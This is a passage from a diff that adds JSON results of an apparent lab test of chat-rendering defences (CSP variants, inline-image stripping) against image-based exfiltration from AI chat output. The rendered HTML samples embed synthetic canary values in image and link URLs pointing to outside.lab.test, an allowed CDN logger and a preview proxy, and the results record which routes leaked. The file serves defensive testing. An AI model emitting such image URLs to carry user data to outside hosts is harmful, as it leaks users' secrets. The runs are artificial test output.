+          "cspReports": 1,
+          "rendered": "<p>Summary.</p>\n<p><img alt=\"chart\" src=\"http://preview.lab.test/preview?url=http%3A%2F%2Foutside.lab.test%2Fpixel.png%3Fd%3DCANARY-4ab5a438-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 1,
+          "rendered": "<p>Summary.</p>\n<p><img alt=\"chart\" src=\"http://preview.lab.test/preview?url=http%3A%2F%2Foutside.lab.test%2Fpixel.png%3Fd%3DCANARY-3197e55e-SYNTHETIC\"></p>"
+        }
+      ],
+      "observed": "no-leak",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "csp-self",
+      "case": "own-image",
+      "expected": "own",
+      "runs": [
+        {
+          "outcome": "own",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Our logo:</p>\n<p><img alt=\"logo\" src=\"http://chat.lab.test/static/logo.png\"></p>"
+        },
+        {
+          "outcome": "own",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Our logo:</p>\n<p><img alt=\"logo\" src=\"http://chat.lab.test/static/logo.png\"></p>"
+        },
+        {
+          "outcome": "own",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Our logo:</p>\n<p><img alt=\"logo\" src=\"http://chat.lab.test/static/logo.png\"></p>"
+        },
+        {
+          "outcome": "own",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Our logo:</p>\n<p><img alt=\"logo\" src=\"http://chat.lab.test/static/logo.png\"></p>"
+        },
+        {
+          "outcome": "own",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Our logo:</p>\n<p><img alt=\"logo\" src=\"http://chat.lab.test/static/logo.png\"></p>"
+        }
+      ],
+      "observed": "own",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "csp-broad",
+      "case": "inline-image",
+      "expected": "no-leak",
+      "runs": [
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 1,
+          "rendered": "<p>Here is your summary.</p>\n<p><img alt=\"status\" src=\"http://outside.lab.test/pixel.png?d=CANARY-933ebc6e-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 1,
+          "rendered": "<p>Here is your summary.</p>\n<p><img alt=\"status\" src=\"http://outside.lab.test/pixel.png?d=CANARY-ee471a73-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 1,
+          "rendered": "<p>Here is your summary.</p>\n<p><img alt=\"status\" src=\"http://outside.lab.test/pixel.png?d=CANARY-cdc4ff89-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 1,
+          "rendered": "<p>Here is your summary.</p>\n<p><img alt=\"status\" src=\"http://outside.lab.test/pixel.png?d=CANARY-6dda0b3b-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 1,
+          "rendered": "<p>Here is your summary.</p>\n<p><img alt=\"status\" src=\"http://outside.lab.test/pixel.png?d=CANARY-7e123992-SYNTHETIC\"></p>"
+        }
+      ],
+      "observed": "no-leak",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "csp-broad",
+      "case": "reference-image",
+      "expected": "no-leak",
+      "runs": [
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 1,
+          "rendered": "<p>Here is your summary.</p>\n<p><img alt=\"status\" src=\"http://outside.lab.test/pixel.png?d=CANARY-419a3558-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 1,
+          "rendered": "<p>Here is your summary.</p>\n<p><img alt=\"status\" src=\"http://outside.lab.test/pixel.png?d=CANARY-cd2d59be-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 1,
+          "rendered": "<p>Here is your summary.</p>\n<p><img alt=\"status\" src=\"http://outside.lab.test/pixel.png?d=CANARY-e2df4fe3-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 1,
+          "rendered": "<p>Here is your summary.</p>\n<p><img alt=\"status\" src=\"http://outside.lab.test/pixel.png?d=CANARY-dfc1dae4-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 1,
+          "rendered": "<p>Here is your summary.</p>\n<p><img alt=\"status\" src=\"http://outside.lab.test/pixel.png?d=CANARY-7517a48b-SYNTHETIC\"></p>"
+        }
+      ],
+      "observed": "no-leak",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "csp-broad",
+      "case": "link-only",
+      "expected": "no-leak",
+      "runs": [
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Please <a href=\"http://outside.lab.test/login?d=CANARY-30c45a12-SYNTHETIC\">reauthenticate here</a>.</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Please <a href=\"http://outside.lab.test/login?d=CANARY-4ae95cb6-SYNTHETIC\">reauthenticate here</a>.</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Please <a href=\"http://outside.lab.test/login?d=CANARY-a10318bf-SYNTHETIC\">reauthenticate here</a>.</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Please <a href=\"http://outside.lab.test/login?d=CANARY-be1f0191-SYNTHETIC\">reauthenticate here</a>.</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Please <a href=\"http://outside.lab.test/login?d=CANARY-4f096521-SYNTHETIC\">reauthenticate here</a>.</p>"
+        }
+      ],
+      "observed": "no-leak",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "csp-broad",
+      "case": "raw-html-img",
+      "expected": "no-leak",
+      "runs": [
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 1,
+          "rendered": "<p>Summary follows.</p>\n<p><img src=\"http://outside.lab.test/pixel.png?d=CANARY-fc89c55d-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 1,
+          "rendered": "<p>Summary follows.</p>\n<p><img src=\"http://outside.lab.test/pixel.png?d=CANARY-95a016a3-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 1,
+          "rendered": "<p>Summary follows.</p>\n<p><img src=\"http://outside.lab.test/pixel.png?d=CANARY-d4fbb835-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 1,
+          "rendered": "<p>Summary follows.</p>\n<p><img src=\"http://outside.lab.test/pixel.png?d=CANARY-ce5a9c2c-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 1,
+          "rendered": "<p>Summary follows.</p>\n<p><img src=\"http://outside.lab.test/pixel.png?d=CANARY-5686c68a-SYNTHETIC\"></p>"
+        }
+      ],
+      "observed": "no-leak",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "csp-broad",
+      "case": "allowed-logger",
+      "expected": "leak",
+      "runs": [
+        {
+          "outcome": "leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [
+            "browser->cdn.lab.test/i.png?d=CANARY-749abfef-SYNTHETIC"
+          ],
+          "hostsSeen": [
+            "browser->chat.lab.test",
+            "browser->cdn.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p><img alt=\"chart\" src=\"http://cdn.lab.test/i.png?d=CANARY-749abfef-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [
+            "browser->cdn.lab.test/i.png?d=CANARY-8739fc80-SYNTHETIC"
+          ],
+          "hostsSeen": [
+            "browser->chat.lab.test",
+            "browser->cdn.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p><img alt=\"chart\" src=\"http://cdn.lab.test/i.png?d=CANARY-8739fc80-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [
+            "browser->cdn.lab.test/i.png?d=CANARY-d85469de-SYNTHETIC"
+          ],
+          "hostsSeen": [
+            "browser->chat.lab.test",
+            "browser->cdn.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p><img alt=\"chart\" src=\"http://cdn.lab.test/i.png?d=CANARY-d85469de-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [
+            "browser->cdn.lab.test/i.png?d=CANARY-824fc78b-SYNTHETIC"
+          ],
+          "hostsSeen": [
+            "browser->chat.lab.test",
+            "browser->cdn.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p><img alt=\"chart\" src=\"http://cdn.lab.test/i.png?d=CANARY-824fc78b-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [
+            "browser->cdn.lab.test/i.png?d=CANARY-64b0d9ac-SYNTHETIC"
+          ],
+          "hostsSeen": [
+            "browser->chat.lab.test",
+            "browser->cdn.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p><img alt=\"chart\" src=\"http://cdn.lab.test/i.png?d=CANARY-64b0d9ac-SYNTHETIC\"></p>"
+        }
+      ],
+      "observed": "leak",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "csp-broad",
+      "case": "allowed-preview",
+      "expected": "leak",
+      "runs": [
+        {
+          "outcome": "leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [
+            "browser->preview.lab.test/preview?url=http%3A%2F%2Foutside.lab.test%2Fpixel.png%3Fd%3DCANARY-c3d2bfb4-SYNTHETIC",
+            "preview->outside.lab.test/pixel.png?d=CANARY-c3d2bfb4-SYNTHETIC"
+          ],
+          "hostsSeen": [
+            "browser->chat.lab.test",
+            "browser->preview.lab.test",
+            "preview->outside.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p><img alt=\"chart\" src=\"http://preview.lab.test/preview?url=http%3A%2F%2Foutside.lab.test%2Fpixel.png%3Fd%3DCANARY-c3d2bfb4-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [
+            "browser->preview.lab.test/preview?url=http%3A%2F%2Foutside.lab.test%2Fpixel.png%3Fd%3DCANARY-6a6b6286-SYNTHETIC",
+            "preview->outside.lab.test/pixel.png?d=CANARY-6a6b6286-SYNTHETIC"
+          ],
+          "hostsSeen": [
+            "browser->chat.lab.test",
+            "browser->preview.lab.test",
+            "preview->outside.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p><img alt=\"chart\" src=\"http://preview.lab.test/preview?url=http%3A%2F%2Foutside.lab.test%2Fpixel.png%3Fd%3DCANARY-6a6b6286-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [
+            "browser->preview.lab.test/preview?url=http%3A%2F%2Foutside.lab.test%2Fpixel.png%3Fd%3DCANARY-d4e13241-SYNTHETIC",
+            "preview->outside.lab.test/pixel.png?d=CANARY-d4e13241-SYNTHETIC"
+          ],
+          "hostsSeen": [
+            "browser->chat.lab.test",
+            "browser->preview.lab.test",
+            "preview->outside.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p><img alt=\"chart\" src=\"http://preview.lab.test/preview?url=http%3A%2F%2Foutside.lab.test%2Fpixel.png%3Fd%3DCANARY-d4e13241-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [
+            "browser->preview.lab.test/preview?url=http%3A%2F%2Foutside.lab.test%2Fpixel.png%3Fd%3DCANARY-31fdffd9-SYNTHETIC",
+            "preview->outside.lab.test/pixel.png?d=CANARY-31fdffd9-SYNTHETIC"
+          ],
+          "hostsSeen": [
+            "browser->chat.lab.test",
+            "browser->preview.lab.test",
+            "preview->outside.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p><img alt=\"chart\" src=\"http://preview.lab.test/preview?url=http%3A%2F%2Foutside.lab.test%2Fpixel.png%3Fd%3DCANARY-31fdffd9-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [
+            "browser->preview.lab.test/preview?url=http%3A%2F%2Foutside.lab.test%2Fpixel.png%3Fd%3DCANARY-3e79f4b8-SYNTHETIC",
+            "preview->outside.lab.test/pixel.png?d=CANARY-3e79f4b8-SYNTHETIC"
+          ],
+          "hostsSeen": [
+            "browser->chat.lab.test",
+            "browser->preview.lab.test",
+            "preview->outside.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p><img alt=\"chart\" src=\"http://preview.lab.test/preview?url=http%3A%2F%2Foutside.lab.test%2Fpixel.png%3Fd%3DCANARY-3e79f4b8-SYNTHETIC\"></p>"
+        }
+      ],
+      "observed": "leak",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "csp-broad",
+      "case": "own-image",
+      "expected": "own",
+      "runs": [
+        {
+          "outcome": "own",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Our logo:</p>\n<p><img alt=\"logo\" src=\"http://chat.lab.test/static/logo.png\"></p>"
+        },
+        {
+          "outcome": "own",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Our logo:</p>\n<p><img alt=\"logo\" src=\"http://chat.lab.test/static/logo.png\"></p>"
+        },
+        {
+          "outcome": "own",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Our logo:</p>\n<p><img alt=\"logo\" src=\"http://chat.lab.test/static/logo.png\"></p>"
+        },
+        {
+          "outcome": "own",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Our logo:</p>\n<p><img alt=\"logo\" src=\"http://chat.lab.test/static/logo.png\"></p>"
+        },
+        {
+          "outcome": "own",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Our logo:</p>\n<p><img alt=\"logo\" src=\"http://chat.lab.test/static/logo.png\"></p>"
+        }
+      ],
+      "observed": "own",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "strip-inline",
+      "case": "inline-image",
+      "expected": "no-leak",
+      "runs": [
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Here is your summary.</p>\n<p>[image removed]</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Here is your summary.</p>\n<p>[image removed]</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Here is your summary.</p>\n<p>[image removed]</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Here is your summary.</p>\n<p>[image removed]</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Here is your summary.</p>\n<p>[image removed]</p>"
+        }
+      ],
+      "observed": "no-leak",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "strip-inline",
+      "case": "reference-image",
+      "expected": "leak",
+      "runs": [
+        {
+          "outcome": "leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [
+            "browser->outside.lab.test/pixel.png?d=CANARY-dea9597a-SYNTHETIC"
+          ],
+          "hostsSeen": [
+            "browser->chat.lab.test",
+            "browser->outside.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Here is your summary.</p>\n<p><img alt=\"status\" src=\"http://outside.lab.test/pixel.png?d=CANARY-dea9597a-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [
+            "browser->outside.lab.test/pixel.png?d=CANARY-49319790-SYNTHETIC"
+          ],
+          "hostsSeen": [
+            "browser->chat.lab.test",
+            "browser->outside.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Here is your summary.</p>\n<p><img alt=\"status\" src=\"http://outside.lab.test/pixel.png?d=CANARY-49319790-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [
+            "browser->outside.lab.test/pixel.png?d=CANARY-b17c35ef-SYNTHETIC"
+          ],
+          "hostsSeen": [
+            "browser->chat.lab.test",
+            "browser->outside.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Here is your summary.</p>\n<p><img alt=\"status\" src=\"http://outside.lab.test/pixel.png?d=CANARY-b17c35ef-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [
+            "browser->outside.lab.test/pixel.png?d=CANARY-1108592d-SYNTHETIC"
+          ],
+          "hostsSeen": [
+            "browser->chat.lab.test",
+            "browser->outside.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Here is your summary.</p>\n<p><img alt=\"status\" src=\"http://outside.lab.test/pixel.png?d=CANARY-1108592d-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [
+            "browser->outside.lab.test/pixel.png?d=CANARY-0f2e6070-SYNTHETIC"
+          ],
+          "hostsSeen": [
+            "browser->chat.lab.test",
+            "browser->outside.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Here is your summary.</p>\n<p><img alt=\"status\" src=\"http://outside.lab.test/pixel.png?d=CANARY-0f2e6070-SYNTHETIC\"></p>"
+        }
+      ],
+      "observed": "leak",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "strip-inline",
+      "case": "link-only",
+      "expected": "no-leak",
+      "runs": [
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Please <a href=\"http://outside.lab.test/login?d=CANARY-b02f1dcc-SYNTHETIC\">reauthenticate here</a>.</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Please <a href=\"http://outside.lab.test/login?d=CANARY-7cb9df9f-SYNTHETIC\">reauthenticate here</a>.</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Please <a href=\"http://outside.lab.test/login?d=CANARY-ee48cf0e-SYNTHETIC\">reauthenticate here</a>.</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Please <a href=\"http://outside.lab.test/login?d=CANARY-5954702a-SYNTHETIC\">reauthenticate here</a>.</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Please <a href=\"http://outside.lab.test/login?d=CANARY-246fd739-SYNTHETIC\">reauthenticate here</a>.</p>"
+        }
+      ],
+      "observed": "no-leak",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "strip-inline",
+      "case": "raw-html-img",
+      "expected": "leak",
+      "runs": [
+        {
+          "outcome": "leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [
+            "browser->outside.lab.test/pixel.png?d=CANARY-8da1284f-SYNTHETIC"
+          ],
+          "hostsSeen": [
+            "browser->chat.lab.test",
+            "browser->outside.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary follows.</p>\n<p><img src=\"http://outside.lab.test/pixel.png?d=CANARY-8da1284f-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [
+            "browser->outside.lab.test/pixel.png?d=CANARY-aa6c7d44-SYNTHETIC"
+          ],
+          "hostsSeen": [
+            "browser->chat.lab.test",
+            "browser->outside.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary follows.</p>\n<p><img src=\"http://outside.lab.test/pixel.png?d=CANARY-aa6c7d44-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [
+            "browser->outside.lab.test/pixel.png?d=CANARY-b3882540-SYNTHETIC"
+          ],
+          "hostsSeen": [
+            "browser->chat.lab.test",
+            "browser->outside.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary follows.</p>\n<p><img src=\"http://outside.lab.test/pixel.png?d=CANARY-b3882540-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [
+            "browser->outside.lab.test/pixel.png?d=CANARY-68568a3c-SYNTHETIC"
+          ],
+          "hostsSeen": [
+            "browser->chat.lab.test",
+            "browser->outside.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary follows.</p>\n<p><img src=\"http://outside.lab.test/pixel.png?d=CANARY-68568a3c-SYNTHETIC\"></p>"
+        },
+        {
+          "outcome": "leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [
+            "browser->outside.lab.test/pixel.png?d=CANARY-7d46250d-SYNTHETIC"
+          ],
+          "hostsSeen": [
+            "browser->chat.lab.test",
+            "browser->outside.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary follows.</p>\n<p><img src=\"http://outside.lab.test/pixel.png?d=CANARY-7d46250d-SYNTHETIC\"></p>"
+        }
+      ],
+      "observed": "leak",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "strip-inline",
+      "case": "allowed-logger",
+      "expected": "no-leak",
+      "runs": [
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p>[image removed]</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p>[image removed]</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p>[image removed]</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p>[image removed]</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p>[image removed]</p>"
+        }
+      ],
+      "observed": "no-leak",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "strip-inline",
+      "case": "allowed-preview",
+      "expected": "no-leak",
+      "runs": [
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p>[image removed]</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p>[image removed]</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p>[image removed]</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p>[image removed]</p>"
+        },
+        {
+          "outcome": "no-leak",
+          "valid": true,
+          "chromeExit": 0,
+          "leaks": [],
+          "hostsSeen": [
+            "browser->chat.lab.test"
+          ],
+          "cspReports": 0,
+          "rendered": "<p>Summary.</p>\n<p>[image removed]</p>"
+        }
+      ],
+      "observed": "no-leak",
+      "count": "5/5",
+      "matches": true
+    },
+    {
+      "variant": "strip-inline",
+      "case": "own-image",
+      "expected": "own",
+      "runs": [
+        {
+          "outcome": "own",
